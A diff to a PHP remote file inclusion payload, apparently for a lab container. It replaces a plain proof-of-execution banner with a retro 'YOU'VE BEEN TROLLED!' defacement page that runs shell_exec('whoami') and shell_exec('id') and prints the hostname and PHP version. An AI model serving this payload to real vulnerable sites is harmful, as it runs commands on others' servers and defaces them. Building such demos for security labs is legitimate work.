@@ -1,19 +1,135 @@
 <?php
-/**
- * Benign RFI Proof-of-Execution File
- *
- * Served as .txt from the internal rfi-server container so the HTTP server
- * delivers raw PHP source code to the vulnerable target, which then parses
- * and executes it via include().
- *
- * Contains only benign, read-only system identification calls.
+/*
+ * evil.txt
+ * CLASSIFIED // TOTALLY NOT A VIRUS
+ * EST. 2003
  */
-echo "<div style='border:2px solid #ef4444; background:#2a1215; color:#fecaca; padding:1rem; border-radius:8px; font-family:monospace;'>";
-echo "<strong>[RFI PROOF OF EXECUTION]</strong><br>";
-echo "Remote file successfully fetched from <code>rfi-server</code> and executed on target.<br><br>";
-echo "<strong>Executed as (whoami):</strong> " . htmlspecialchars(trim((string) shell_exec('whoami'))) . "<br>";
-echo "<strong>User/Group (id):</strong> " . htmlspecialchars(trim((string) shell_exec('id'))) . "<br>";
-echo "<strong>Container Hostname:</strong> " . htmlspecialchars(gethostname() ?: 'unknown') . "<br>";
-echo "<strong>PHP Version:</strong> " . htmlspecialchars(PHP_VERSION);
-echo "</div>";
+
+$whoami = htmlspecialchars(trim((string) shell_exec('whoami')));
+$id     = htmlspecialchars(trim((string) shell_exec('id')));
+$host   = htmlspecialchars(gethostname() ?: 'unknown');
+$php    = htmlspecialchars(PHP_VERSION);
+
+echo <<<HTML
+<style>
+    body {
+        background: #000 !important;
+        color: #00ff00 !important;
+        font-family: "Courier New", monospace !important;
+    }
+
+    .troll {
+        background: #000;
+        border: 3px ridge #00ff00;
+        padding: 25px;
+        margin: 20px auto;
+        max-width: 850px;
+        text-align: center;
+        box-shadow: 0 0 25px #00ff00;
+    }
+
+    .headline {
+        color: #ff0000;
+        font-size: 34px;
+        font-weight: bold;
+        text-shadow: 3px 3px #660000;
+    }
+
+    .subtitle {
+        color: #ffff00;
+        font-size: 16px;
+    }
+
+    .blink {
+        animation: blink 0.7s step-end infinite;
+    }
+
+    @keyframes blink {
+        50% { opacity: 0; }
+    }
+
+    .data {
+        color: #00ffff;
+        text-align: left;
+        border: 1px dashed #00ff00;
+        padding: 15px;
+        margin-top: 20px;
+        overflow-wrap: anywhere;
+    }
+
+    .footer {
+        color: #ff00ff;
+        font-size: 12px;
+        margin-top: 25px;
+    }
+
+    hr {
+        border: 1px dashed #00ff00;
+    }
+</style>
+
+<div class="troll">
+
+<pre style="color:#00ff00;font-size:12px;">
+ _   _    ___    ____   _  __  _____   ____  
+| | | |  / _ \  / ___| | |/ / | ____| |  _ \ 
+| |_| | | |_| | | |    | ' /  |  _|   | | | |
+|  _  | |  _  | | |___ | . \  | |___  | |_| |
+|_| |_| |_| |_| \____| |_|\_\ |_____| |____/ 
+</pre>
+
+<div class="headline blink">
+    YOU'VE BEEN TROLLED!
+</div>
+
+<p class="subtitle">
+    >>> YOUR SERVER HAS BEEN VISITED BY THE INTERNET GHOST <<<
+</p>
+
+<hr>
+
+<h2 style="color:#ff0000;">
+    [!!!] REMOTE FILE INCLUSION SUCCESSFUL [!!!]
+</h2>
+
+<div class="data">
+    <strong style="color:#ff00ff;">
+        ===== TARGET SYSTEM INFORMATION =====
+    </strong>
+    <br><br>
+
+    <span style="color:#00ff00;">[+] EXECUTED AS:</span>
+    {$whoami}<br>
+
+    <span style="color:#00ff00;">[+] USER/GROUP:</span>
+    {$id}<br>
+
+    <span style="color:#00ff00;">[+] HOSTNAME:</span>
+    {$host}<br>
+
+    <span style="color:#00ff00;">[+] PHP VERSION:</span>
+    {$php}<br>
+
+    <br>
+</div>
+
+<hr>
+
+<pre style="color:#ff00ff;">
+    .-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-.
+    |  OWNED BY: THE JIGSAW GANG    |
+    |  STATUS: PROOF OF EXECUTION   |
+    '-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-'
+</pre>
+
+<div class="footer">
+    Best viewed in Internet Explorer 6.0 at 1024x768.
+    <br>
+    Powered by PHP, bad decisions &amp; questionable HTML.
+    <br><br>
+    <span class="blink">*** END OF TRANSMISSION ***</span>
+</div>
+
+</div>
+HTML;
 ?>
